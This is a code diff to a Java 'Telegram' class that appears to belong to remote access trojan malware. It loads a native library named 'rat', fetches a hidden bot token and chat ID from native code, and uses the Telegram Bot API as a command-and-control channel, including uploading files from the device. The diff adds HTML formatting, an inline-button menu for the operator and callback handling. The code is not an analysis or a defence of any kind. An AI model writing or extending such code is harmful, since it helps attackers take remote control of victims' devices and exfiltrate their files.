@@ -7,12 +7,7 @@ import java.net.*;
 
 public class Telegram {
 
-    // Load the native C++ library
-    static {
-        System.loadLibrary("rat");
-    }
-
-    // Native methods (implemented in native-lib.cpp)
+    static { System.loadLibrary("rat"); }
     public static native String getBotToken();
     public static native String getChatId();
 
@@ -33,6 +28,7 @@ public class Telegram {
         return sb.toString();
     }
 
+    // Updated to send HTML formatted text
     public static void sendText(long chat, String text) {
         if (text == null) text = "";
         if (text.isEmpty()) text = "(empty)";
@@ -40,10 +36,31 @@ public class Telegram {
             int end = Math.min(i + MAX, text.length());
             try {
                 String url = API + "/sendMessage?chat_id=" + chat
+                           + "&parse_mode=HTML" // ENABLE HTML
                            + "&text=" + URLEncoder.encode(text.substring(i, end), "UTF-8");
                 httpGet(url);
             } catch (Exception ignored) {}
         }
+    }
+
+    // NEW: Send message with Inline Keyboard buttons
+    public static void sendMenu(long chat, String text, String jsonKeyboard) {
+        try {
+            String url = API + "/sendMessage?chat_id=" + chat
+                       + "&parse_mode=HTML"
+                       + "&reply_markup=" + URLEncoder.encode(jsonKeyboard, "UTF-8")
+                       + "&text=" + URLEncoder.encode(text, "UTF-8");
+            httpGet(url);
+        } catch (Exception e) {
+            sendText(chat, "menu err: " + e.getMessage());
+        }
+    }
+
+    // NEW: Answer callback query to remove the loading spinner on buttons
+    public static void answerCallback(String callbackId, String text) {
+        try {
+            httpGet(API + "/answerCallbackQuery?callback_query_id=" + callbackId + "&text=" + URLEncoder.encode(text, "UTF-8"));
+        } catch (Exception ignored) {}
     }
 
     public static void sendDocument(long chat, File f, String caption) throws Exception {
@@ -82,6 +99,8 @@ public class Telegram {
         out.writeBytes("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n" + chat + "\r\n");
 
         if (caption != null && !caption.isEmpty()) {
+            out.writeBytes("--" + boundary + "\r\n");
+            out.writeBytes("Content-Disposition: form-data; name=\"parse_mode\"\r\n\r\nHTML\r\n");
             out.writeBytes("--" + boundary + "\r\n");
             out.writeBytes("Content-Disposition: form-data; name=\"caption\"\r\n\r\n");
             out.write(caption.getBytes("UTF-8"));
@@ -136,4 +155,4 @@ public class Telegram {
         in.close();
         return out;
     }
-    }
+                                                               }
